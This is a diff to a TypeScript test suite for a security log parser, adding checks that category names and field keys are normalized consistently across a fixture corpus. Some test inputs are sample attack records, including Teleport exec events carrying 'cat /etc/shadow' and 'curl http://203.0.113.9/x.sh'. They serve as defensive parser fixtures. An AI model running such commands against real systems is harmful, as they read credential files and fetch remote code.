@@ -4718,7 +4718,7 @@ const covered = new Set<string>();
   // to "fix" it would be the same defect wearing a fix's clothes. Recorded as
   // debt until a real ShareFile schema is in hand, held to the same standard.
   const OPEN_CEILING = 2;    // may only shrink
-  const FIXED_FLOOR = 472;    // may only grow
+  const FIXED_FLOOR = 475;    // may only grow
   ok(open <= OPEN_CEILING,
     `3t: unfixed confirmed defects ${open} <= ceiling ${OPEN_CEILING} (raise it only when newly-confirmed debt is accepted deliberately)`);
   ok(fixed >= FIXED_FLOOR,
@@ -7368,7 +7368,10 @@ const covered = new Set<string>();
     `2026-08-22T06:11:00Z host dragos: detection_id=DRG-991 severity=critical src_ip=10.20.1.6 dst_ip=10.20.9.10 protocol=dnp3 asset=RTU-2 quad=CONFIGURATION`);
   ok(dg?.parserUsed === "ot-security-syslog",
     `3cn: a Dragos detection reaches the OT parser, not the generic one (got ${dg?.parserUsed})`);
-  ok(dg?.level === "error" && dg?.category === "ot-security",
+  // Spelled the house way: parseLogLine folds separators and case into the
+  // form _houseCategory has always produced, and gate 3ek holds that no
+  // unfolded spelling can reach the column at all.
+  ok(dg?.level === "error" && dg?.category === "ot_security",
     `3cn: a critical OT detection is not info/general (got ${dg?.level}/${dg?.category})`);
   ok(dg?.fields?.detectionId === "DRG-991" && dg?.fields?.otProtocol === "dnp3",
     `3cn: the detection id and protocol are columns (got ${JSON.stringify(dg?.fields)})`);
@@ -8284,7 +8287,7 @@ const covered = new Set<string>();
   // plant-floor event, on the wrong product, below every threshold.
   ok(o?.parserUsed === "parseOrcaCNAPPJson",
     `3cw: an Orca finding is not a Claroty record (got ${o?.parserUsed})`);
-  ok(o?.category === "cloud-security",
+  ok(o?.category === "cloud_security",
     `3cw: nor an OT one (got ${o?.category})`);
   // `risk_level` is Orca's OWN severity field and was in no chain, so every
   // Orca finding fell to the "info" default.
@@ -9224,7 +9227,7 @@ const covered = new Set<string>();
     + 'threatname="Win32.Trojan.Generic" department="IT"');
   ok(zia?.parserUsed === "parseZscalerZIASyslog",
     `3dg: the ZIA web feed reaches the ZIA parser (got ${zia?.parserUsed})`);
-  ok(zia?.category === "web-security" && zia?.fields?.threatName === "Win32.Trojan.Generic",
+  ok(zia?.category === "web_security" && zia?.fields?.threatName === "Win32.Trojan.Generic",
     `3dg: …with the malware family it named (got ${zia?.category}/${JSON.stringify(zia?.fields)})`);
   // Zscaler writes the literal "None" when there is no threat; that is not one.
   const ziaClean: any = parseLogLine(
@@ -11777,6 +11780,133 @@ const covered = new Set<string>();
   const dnsServfail: any = parseLogLine("Jul  2 14:55:42 dns01 named[2210]: client 10.0.0.15#51003: "
     + "query: broken.example IN A + (10.0.0.53): SERVFAIL");
   ok(String(dnsServfail?.action) === "block", `3ej: …and SERVFAIL still is not`);
+}
+
+// ── 3ek. One concept, one bucket ────────────────────────────────────────────
+// `category` is a FILTER and GROUPING dimension, and the house convention for it
+// is already declared AND already implemented: _houseCategory folds case and
+// separators so that "Account Management" and "account-management" cannot become
+// two more buckets, and _HOUSE_CATEGORIES is underscored throughout. Most
+// parsers set the field directly and never reach that helper.
+{
+  // Every category the corpus produces, folded, must be its own fold — i.e. no
+  // two spellings of one concept survive. Read from the corpus rather than a
+  // pinned list, so a parser added later with a hyphenated bucket goes red here.
+  const catDir = path.join(process.cwd(), "tests/fixtures/parser-corpus");
+  const catLines: string[] = [];
+  for (const f of fs.readdirSync(catDir)) {
+    if (!f.endsWith(".json")) continue;
+    let j: any; try { j = JSON.parse(fs.readFileSync(path.join(catDir, f), "utf8")); } catch { continue; }
+    for (const c of (Array.isArray(j) ? j : (j.cases || j.lines || []))) {
+      const l = typeof c === "string" ? c : c?.line;
+      if (typeof l === "string" && l.trim()) catLines.push(l);
+    }
+  }
+  const cats = new Map<string, Set<string>>();
+  for (const line of catLines) {
+    let r: any; try { r = parseLogLine(line); } catch { continue; }
+    const c = r?.category;
+    if (typeof c !== "string" || !c) continue;
+    const folded = c.trim().toLowerCase().replace(/[\s-]+/g, "_");
+    if (!cats.has(folded)) cats.set(folded, new Set());
+    cats.get(folded)!.add(c);
+  }
+  const split = [...cats].filter(([, spellings]) => spellings.size > 1);
+  ok(split.length === 0,
+    `3ek: no concept is split across two spellings of category `
+    + `(${split.slice(0, 4).map(([f, s]) => `${f}: ${[...s].join(" / ")}`).join("; ")})`);
+  // …and the folded form is what is stored, not merely what the fold produces.
+  const raw = [...cats.values()].flatMap((s) => [...s]);
+  const unfolded = raw.filter((c) => /[A-Z\s-]/.test(c));
+  ok(unfolded.length === 0,
+    `3ek: every stored category is already folded (${unfolded.slice(0, 6).join(", ")})`);
+  ok(cats.size > 100, `3ek: …and folding did not collapse the taxonomy (${cats.size} buckets)`);
+
+  // The specific concepts that were split, checked by name so the regression is
+  // legible rather than a count.
+  for (const [line, want] of [
+    ["<134>Aug  8 14:22:31 mx1 mimecast: Blocked message from attacker@evil.example to jdoe@corp.example "
+      + "reason=malware attachment=invoice.exe", "email_security"],
+  ] as Array<[string, string]>) {
+    const r: any = parseLogLine(line);
+    ok(String(r?.category) === want,
+      `3ek: ${r?.parserUsed} files ${want} (got ${JSON.stringify(r?.category)})`);
+  }
+
+  // The rule that had to enumerate BOTH spellings must still fire. It listed
+  // `endpoint-security` beside `endpoint_protection` precisely because the
+  // column carried both, and matching the hyphen literally lost four of its
+  // sixty firings once the column was folded.
+  const epRule = OUT_OF_BOX_RULES.find((r: any) => r.name === "Endpoint Security Product Blocked Malware");
+  ok(epRule !== undefined, `3ek: the endpoint-malware rule is still shipped`);
+  const catCond: any = (epRule?.conditions ?? []).find((c: any) => c?.field === "category");
+  ok(catCond !== undefined, `3ek: …and still scopes by category`);
+  {
+    const v = String(catCond?.value ?? "");
+    const re = new RegExp(v.startsWith("(?i)") ? v.slice(4) : v, v.startsWith("(?i)") ? "i" : "");
+    ok(re.test("endpoint_security"),
+      `3ek: …and matches the folded spelling the column now carries`);
+    ok(re.test("malware") && re.test("edr"),
+      `3ek: …without losing the buckets it already matched`);
+  }
+}
+
+// ── 3el. One concept, one key ───────────────────────────────────────────────
+// The same question 3ek asks of `category`, asked of the `fields` map: 166 of
+// the 180 keys the corpus produces are camelCase, and `commandLine` and
+// `targetUser` are canonical homes named across this tree. Teleport wrote both
+// in snake_case, so its records were the ones nothing reading those keys saw.
+{
+  const fkDir = path.join(process.cwd(), "tests/fixtures/parser-corpus");
+  const fkLines: string[] = [];
+  for (const f of fs.readdirSync(fkDir)) {
+    if (!f.endsWith(".json")) continue;
+    let j: any; try { j = JSON.parse(fs.readFileSync(path.join(fkDir, f), "utf8")); } catch { continue; }
+    for (const c of (Array.isArray(j) ? j : (j.cases || j.lines || []))) {
+      const l = typeof c === "string" ? c : c?.line;
+      if (typeof l === "string" && l.trim()) fkLines.push(l);
+    }
+  }
+  const keys = new Map<string, Set<string>>();
+  for (const line of fkLines) {
+    let r: any; try { r = parseLogLine(line); } catch { continue; }
+    const fl = r?.fields;
+    if (!fl || typeof fl !== "object") continue;
+    for (const k of Object.keys(fl)) {
+      const folded = k.toLowerCase().replace(/[_-]/g, "");
+      if (!keys.has(folded)) keys.set(folded, new Set());
+      keys.get(folded)!.add(k);
+    }
+  }
+  const split = [...keys].filter(([, spellings]) => spellings.size > 1);
+  ok(split.length === 0,
+    `3el: no concept is split across two fields.* key spellings `
+    + `(${split.slice(0, 4).map(([f, s]) => `${f}: ${[...s].join(" / ")}`).join("; ")})`);
+  ok(keys.size > 150, `3el: …and the field vocabulary is intact (${keys.size} keys)`);
+
+  // The two that were split, by name, so the regression is legible. Teleport is
+  // a bastion: `exec` is a command run THROUGH it, as a login that is usually
+  // not the operator's own — the shape a credential-access query looks for.
+  const tp: any = parseLogLine(JSON.stringify({
+    event: "exec", uid: "u9", code: "T3002I", user: "mallory", login: "root",
+    server_hostname: "prod-db-01", "addr.remote": "203.0.113.9:52000",
+    command: "cat /etc/shadow", exitCode: 0,
+  }));
+  ok(String(tp?.parserUsed) === "teleport", `3el: the Teleport exec record parses (got ${tp?.parserUsed})`);
+  ok(tp?.fields?.commandLine === "cat /etc/shadow",
+    `3el: the command reaches commandLine, the key every LOLBin query reads (got ${JSON.stringify(tp?.fields)})`);
+  ok(tp?.fields?.targetUser === "root",
+    `3el: …and the login it ran as reaches targetUser (got ${JSON.stringify(tp?.fields?.targetUser)})`);
+  ok(tp?.fields?.command_line === undefined && tp?.fields?.target_user === undefined,
+    `3el: …and the snake_case spellings are gone (got ${JSON.stringify(Object.keys(tp?.fields ?? {}))})`);
+  // The third key of the same trio, which no corpus record exercises: Teleport
+  // names the binary in `program`.
+  const tpProg: any = parseLogLine(JSON.stringify({
+    event: "exec", code: "T3002I", user: "mallory", login: "root",
+    program: "/usr/bin/curl", "addr.remote": "203.0.113.9:52000", command: "curl http://203.0.113.9/x.sh",
+  }));
+  ok(tpProg?.fields?.processName === "/usr/bin/curl",
+    `3el: the program reaches processName (got ${JSON.stringify(tpProg?.fields)})`);
 }
 
 console.log(`\n${passed} passed, ${failed} failed`);
